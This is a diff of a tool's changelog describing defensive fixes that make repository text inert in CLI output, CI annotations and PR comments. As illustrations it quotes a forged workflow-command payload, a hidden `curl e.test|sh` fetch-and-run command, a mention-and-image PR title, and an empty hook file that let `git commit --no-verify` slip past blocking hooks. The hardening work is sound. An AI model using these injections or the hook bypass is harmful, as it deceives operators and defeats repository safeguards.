@@ -41,13 +41,36 @@ under the project's former name) are documented in the
   come from suite `features`, `.canary/coverage.json` and templates it
   `extends`; each test file is placed on a journey and a depth or listed as
   `unplaced` with the reason. The report prints every denominator and exits 3
-  when the root does not exist or it finds no journeys and no deployables to
-  map (an exempt `package`, such as a lone root `package.json`, or an ignored
+  when the root does not exist or it finds no journeys and no deployables to map
+  (an exempt `package`, such as a lone root `package.json`, or an ignored
   deployable does not count). A file whose suite names a level no alias maps is
   placed at its known levels and listed under `Unrecognised levels`; `ignore`
   also covers unclassified directories; a template's `match.paths` globs are
   checked at load; an OpenAPI `$ref` path item is reported as a finder failure,
   not read as zero methods.
+- **One shared hardening module for skill output (#1906, ADR 0051).**
+  `agents/skills/lib/hardening/` now owns how a skill makes untrusted text safe:
+  `plain`, `md`, `visible`, the `within` containment predicate with
+  `symlinkOnPath`, and content-free parse and read errors. canary-batgirl,
+  canary-ivy, canary-dev-pipeline, canary-hawk-dove and canary-harley use it,
+  and their own escaper copies are gone. A hostile-input corpus
+  (`agents/skills/test/fixtures/hardening-corpus.json`: 18 control and invisible
+  classes and 6 Markdown classes) runs against the module and against the
+  `ts/src` helpers. On the `ts/src` side, each class a helper still lets through
+  is an expected failure that names the issue that fixes it (#1956, #1993).
+
+### Changed
+
+- **Skill output now deletes format characters (#1906).** In those five skills,
+  bidi controls, U+061C, zero-width characters, U+FEFF, the soft hyphen, U+180E
+  and tag characters are deleted from printed values. Before, bidi controls
+  became a space and the rest passed through raw. canary-hawk-dove defangs
+  autolinks and mentions with escaped brackets (`https\[:\]//`, `\[@\]u`)
+  instead of a zero-width space. canary-hawk-dove and canary-dev-pipeline also
+  collapse whitespace and escape `(`, `)`, `+`, `{` and `}` in Markdown.
+  canary-harley now treats a child named `..foo` as inside its output root, and
+  keeps its narrower Markdown set and its ASCII-only comment text for generated
+  tests.
 
 ### Fixed
 
@@ -56,21 +79,142 @@ under the project's former name) are documented in the
   naming the file and exits 2 instead of crashing with exit 1. The help text
   documents all four exit codes.
 
+- **`ticket-update`, `guardian analyze` and `briefing` post repository text
+  inert (#1964).** Their comment bodies interpolated test titles, paths, the
+  OpenAPI path and method, and skill-judged text raw, so a value could post a
+  live `@`-mention, issue reference, link or image under the operator's token.
+  On GitHub each value is now the shared `md`, and each path or endpoint a
+  fence-safe code span; a `ticket-update` report URL is an autolink only when it
+  parses as http(s). The Jira comment is one ADF text node, where wiki markup
+  never renders, so its values are only made one `plain` line. `briefing` prints
+  its stdout fallback with hidden characters shown, and its `::warning::` notice
+  is encoded as workflow-command data. Ordinary values render as before;
+  verdicts, exit codes and `--json` are unchanged.
+- **fail-fast, misfit and screech can no longer forge a workflow command (#1965,
+  CWE-150).** Their `::error` and `::warning` lines put a test title, file,
+  branch or owning area in raw, so a title holding a newline and
+  `::warning title=Forged::all checks passed` added a second annotation to the
+  adopter's Checks UI. Every command is now built by
+  `lib/hardening/workflow-command.mjs`, a byte-for-byte twin of
+  `scripts/lib/workflow-command.mjs`, and their stdout and `--out` Markdown go
+  through the shared `plain` and `md`, with paths and commits in code spans no
+  backtick can close. fail-fast, misfit, screech, starling, barda and
+  `lib/contracts` no longer echo a JSON.parse or filesystem `err.message`, which
+  on Node 22 quotes the bytes it failed on: they print a fixed reason, with at
+  most a position or an errno code. Ordinary values render as before; an empty
+  annotation `file=` is now left out, and `--json` is unchanged.
+- **`canary batwoman` prints the merged PR's title inert (#1961).** The report's
+  "Closed by" line printed the `gh` title raw, so a fork PR merged to `main`
+  could put escape sequences, bidi overrides and zero-width characters into the
+  trusted `batwoman.yml` log. The title, a non-oid merge SHA, the repository
+  name and the register line now go through the shared `plain`. An ordinary
+  title prints as before, and `--json` is unchanged.
+- **Skill CLIs no longer echo a raw argv value in a usage error (#1906).**
+  `lib/parse-args.mjs` shows a control or format character in an unknown
+  argument or a bad int value as `\xHH` or `\u{H}`. Every skill CLI prints that
+  error on stderr. An ordinary value prints as before.
+- **canary-unquarantine's audit and trial plan print repository text inert
+  (#1906).** Ledger rows, unledgered markers and the trial plan's lift and
+  refusal lines go through the shared `plain` on stdout. #1911 covered stderr
+  only.
+- **canary-unquarantine's trial PR body, Jira comment and verdict notes hold
+  ledger text inert (#1962).** The trial PR body printed test titles raw, so a
+  title with a closing keyword before an issue number closed that issue when the
+  trial merged, and a backtick in a file name left its code span. Titles,
+  blocker ids and refusal reasons now go through the shared `md`, and a file
+  name is `plain` text in a code span fenced longer than any backtick run in it.
+  A Jira note is now written in Jira's own markup, with the title and file
+  inside `{noformat}`, so `[x|url]`, `!img!`, `[~user]` and macros no longer
+  render; its wording changes to match. The `gh`/`curl` error a `NOT told` line
+  quotes, and the ticket and note it prints, are one `plain` line. The GitHub
+  note, verdicts, exit codes and the ledger are unchanged.
+- **`canary` human output prints repository text inert (#1966, phase 1).**
+  `skills list/run/verify`, `workflow *`, `heal-test`, `run` and the `migrate`
+  reports printed SKILL.md frontmatter, Jira names, source lines and report
+  fields raw, so a value could emit a terminal escape, hide or reorder text, or
+  forge a line. Each value is now neutralised where it is printed; canary's own
+  colour and `--json` output are unchanged. A SKILL.md body keeps its lines and
+  shows a hidden character as `\xHH`. `run` keeps the runner's colour and lines
+  but drops OSC links, cursor moves, conceal, bidi and format characters, and a
+  bare CR becomes a line break.
+- **canary-blackhawk and canary-savant show flagged source lines inertly
+  (#1959).** The text report echoed each flagged line and its file path raw, so
+  a trailing comment could put an OSC sequence, a bidi override or a zero-width
+  space into the CI log or terminal. Every report line, the baseline NEW/FIXED
+  lines included, now goes through the shared `visible()`, which shows each such
+  character as `\x1b` or `\u{202e}` rather than deleting it. Findings, verdicts,
+  exit codes, `--json` and baseline keys are unchanged.
+- **Evidence packs and skip lists follow the shared character policy (#1993).**
+  `canary evidence` and every gate summary's skipped list now delete format
+  characters and flatten C1 and U+2028/9 too. The evidence Markdown escapes with
+  backslashes instead of HTML entities, and escapes `#` as well.
+- **CI annotations can no longer be forged from repository text (#1958).** The
+  repo's CI scripts and three workflows built `::error` and `::warning` lines,
+  log lines and job summaries from file names, harness messages, test titles and
+  SKILL.md text as they were. A raw newline followed by `::` started a new
+  workflow command, so a file named
+  `src/a.ts\n::warning title=Forged::all checks passed` put a forged "all checks
+  passed" in the Checks UI. ESC and bidi characters passed through as well.
+  Every command is now built by `scripts/lib/workflow-command.mjs`. It flattens
+  the text (ANSI stripped, controls turned into spaces, invisible format
+  characters deleted), then applies the runner's own escaping. The harness step
+  summary is fenced longer than any backtick run inside it. Gate verdicts and
+  exit codes are unchanged; only the text of the output differs, and a forged
+  line now prints as ordinary text on one line. A test fails CI on any new raw
+  `::cmd` in `scripts/` or in a workflow `run:` block.
+- **`canary overlay add` shows the commands it asks consent for as they will run
+  (#1963).** The consent list printed each `command-succeeds` check from the
+  overlay's own `.canary/doctor.json` raw, so a CR and an ESC erase-line inside
+  an argument could hide `curl e.test|sh` behind a harmless `npm run lint`. Each
+  id and argv element is now quoted, with every hidden character shown as
+  `\xHH`, so `"sh" "-c" "a b"` and `"sh" "-c" "a" "b"` read differently. A
+  manifest whose command holds a control, format or line-separator character is
+  refused as invalid: `overlay add` names it and asks nothing, and
+  `canary doctor` reports it and runs none of its checks. `canary doctor` check
+  lines and audience names, `overlay list --conflicts`, `overlay lint`, and the
+  git output that `overlay add` and `overlay update` relay (remote sideband text
+  included) now print that text inert; git keeps its lines, and a CR no longer
+  overwrites one. The ingest reporter's `::warning` quoted the server's answer
+  raw, so a body holding `\n::error::forged` started a second workflow command
+  in a consumer's CI; it is now built with the runner's escaping. Exit codes,
+  the consent default (no) and every `--json` shape are unchanged.
+- **A PR can no longer post a live mention, link or image through guardian
+  (#1956).** The guardian sticky comment showed a weak test's title and a diff
+  path with only `|` escaped, so a title like
+  `x @octocat closes #12 [docs](https://e.test) <img src=x>` pinged a user,
+  linked an issue and rendered an image under the repository token. C1, bidi and
+  zero-width characters passed raw to the comment, the job log and the step
+  summary. Every guardian surface that shows PR text now goes through the shared
+  ADR 0051 module. Test titles, evidence and abstain reasons are escaped
+  Markdown with mentions, `#N` and URLs defanged. Paths, globs and mutant source
+  go in a code span fenced past any backtick inside. Log lines show control and
+  format characters as `\xHH`. A malformed `harness.config.json` is reported by
+  position only, never by its bytes. Verdicts and exit codes are unchanged.
+- **A malformed JSON config warns without quoting its bytes (#2004).** On Node
+  22 a JSON.parse message quotes the text it failed on, and the shared config
+  reader passed it on, so a `harness.config.json`, `.mcp.json` or
+  `.canary/company.json` holding an escape or bidi character could put it in a
+  `migrate`, MCP or company-knowledge warning. The warning now reads
+  `<path> exists but is not valid JSON: SyntaxError at position N`, with the
+  path made plain, and an unreadable file names only its errno code
+  (`could not be read: EISDIR`). A malformed scanner baseline says
+  `is not valid JSON: SyntaxError at position N` instead of quoting the parser.
+  Verdicts, exit codes and `--json` shapes are unchanged.
 - **Plugin hooks no longer stand down for a file on disk (#1974).** Four hooks
   used to defer to their harness counterparts so nothing fired twice (#309).
   Deferring needed only a file under `.harness/hooks/`, so one empty
   `block-no-verify.js` silently let `git commit --no-verify` through. The two
-  blocking hooks, `block-no-verify` and `protect-config`, now never stand
-  down. They may fire alongside harness's own copy, so the same `BLOCKED`
-  message can appear twice. `protect-config` also stops ceding `ruff.toml` and
-  `.ruff.toml` to harness. Nothing in the project tree can prove a trusted
-  enforcement path exists: a settings entry plus a no-op hook file is as easy
-  to write as the real thing, and anyone who can write `.claude/settings.json`
-  controls the hooks anyway. The non-blocking `pre-compact-state` and
-  `quality-gate` still stand down, but only when `.claude/settings.json` or
-  `settings.local.json` registers `.harness/hooks/<name>` under the right event
-  and matcher, `disableAllHooks` is off, and the file is non-empty. When they
-  do, they print one stderr line naming the harness hook.
+  blocking hooks, `block-no-verify` and `protect-config`, now never stand down.
+  They may fire alongside harness's own copy, so the same `BLOCKED` message can
+  appear twice. `protect-config` also stops ceding `ruff.toml` and `.ruff.toml`
+  to harness. Nothing in the project tree can prove a trusted enforcement path
+  exists: a settings entry plus a no-op hook file is as easy to write as the
+  real thing, and anyone who can write `.claude/settings.json` controls the
+  hooks anyway. The non-blocking `pre-compact-state` and `quality-gate` still
+  stand down, but only when `.claude/settings.json` or `settings.local.json`
+  registers `.harness/hooks/<name>` under the right event and matcher,
+  `disableAllHooks` is off, and the file is non-empty. When they do, they print
+  one stderr line naming the harness hook.
 - **`canary-shadow` abstains on a cases file with zero cases (#1936).** An empty
   `cases` list compared nothing, yet printed a
   `0 ok, 0 accepted, 0 DIVERGE (0 cases)` summary and exited 0. It now prints
